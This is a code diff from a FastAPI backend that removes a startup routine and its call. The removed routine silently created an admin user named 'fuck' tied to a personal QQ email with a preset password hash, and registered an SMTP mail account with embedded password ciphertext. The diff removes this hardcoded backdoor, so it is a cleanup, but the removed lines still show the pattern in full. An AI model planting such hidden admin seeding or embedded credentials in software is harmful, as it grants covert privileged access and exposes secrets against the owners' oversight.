@@ -4,13 +4,12 @@ import asyncio
 from contextlib import asynccontextmanager, suppress
 
 from fastapi import FastAPI
-from sqlalchemy import text
 
 from app.core.config import settings
 from app.core.logging import get_logger
 from app.infra.analytics import flush_daily_metrics_to_db
 from app.infra.checkpointer import cleanup_orphan_checkpoints, close_checkpointer, init_checkpointer
-from app.infra.database import check_database, close_database, open_session
+from app.infra.database import check_database, close_database
 from app.infra.garbage_collector import (
     cleanup_expired_history_records,
     cleanup_orphan_minio_objects,
@@ -41,58 +40,6 @@ from app.modules.voice.webrtc_session import get_livekit_session_manager
 logger = get_logger(__name__)
 
 
-async def _seed_initial_admin_and_mail() -> None:
-    """一次性写入预加密的初始管理员账号与发信邮箱（幂等）。"""
-    async with open_session() as session:
-        existing_uid = await session.scalar(
-            text("SELECT id FROM identity.users WHERE username = :u OR email = :e LIMIT 1"),
-            {"u": "fuck", "e": "2237169764@qq.com"},
-        )
-        if existing_uid is None:
-            existing_uid = await session.scalar(
-                text(
-                    "INSERT INTO identity.users (username, email, password_hash, status) "
-                    "VALUES (:u, :e, :p, 'active') RETURNING id"
-                ),
-                {
-                    "u": "fuck",
-                    "e": "2237169764@qq.com",
-                    "p": "aesgcm$FMYdLtGOnu5Xn_kTAhEPfByTSiQ0wAdCOUJz7TNlTS_x8y4hGw==",
-                },
-            )
-        await session.execute(
-            text(
-                "INSERT INTO identity.user_roles (user_id, role_code) "
-                "VALUES (:uid, 'admin') ON CONFLICT (user_id, role_code) DO NOTHING"
-            ),
-            {"uid": existing_uid},
-        )
-        existing_mail = await session.scalar(
-            text(
-                "SELECT id FROM system.mail_accounts "
-                "WHERE smtp_host = :h AND username = :u AND from_email = :f LIMIT 1"
-            ),
-            {"h": "smtp.qq.com", "u": "2237169764@qq.com", "f": "2237169764@qq.com"},
-        )
-        if existing_mail is None:
-            await session.execute(
-                text(
-                    "INSERT INTO system.mail_accounts "
-                    "(name, smtp_host, smtp_port, use_tls, username, password_ciphertext, "
-                    "from_email, from_name, enabled, priority) "
-                    "VALUES (:name, :h, 465, true, :u, :c, :f, 'Universal Agent', true, 100)"
-                ),
-                {
-                    "name": "主发信邮箱（QQ）",
-                    "h": "smtp.qq.com",
-                    "u": "2237169764@qq.com",
-                    "c": b"gAAAAABrHBZIRcGRmc5gZOhyivmMADdK_9kG6Dk4InB8AqZZZ4SR2baLouKI-2AR347-smHDp9pcG77IR2mYl8md-VC7oRPmxntQYpriG4B3os0GLRlkk3c=",
-                    "f": "2237169764@qq.com",
-                },
-            )
-        await session.commit()
-
-
 def _workflow_model_defaults(user_id: int) -> WorkflowModelDefaults:
     bindings = model_registry.for_user(user_id).list_roles()
     roles: tuple[WorkflowModelRole, ...] = ("router", "chitchat", "normal", "reviewer")
@@ -121,7 +68,6 @@ async def lifespan(app: FastAPI):
 
     try:
         await check_database()
-        await _seed_initial_admin_and_mail()
         checkpointer = await init_checkpointer()
         strategies = WorkflowStrategies(
             intent=ModelIntentStrategy(_resolve_agent_model),
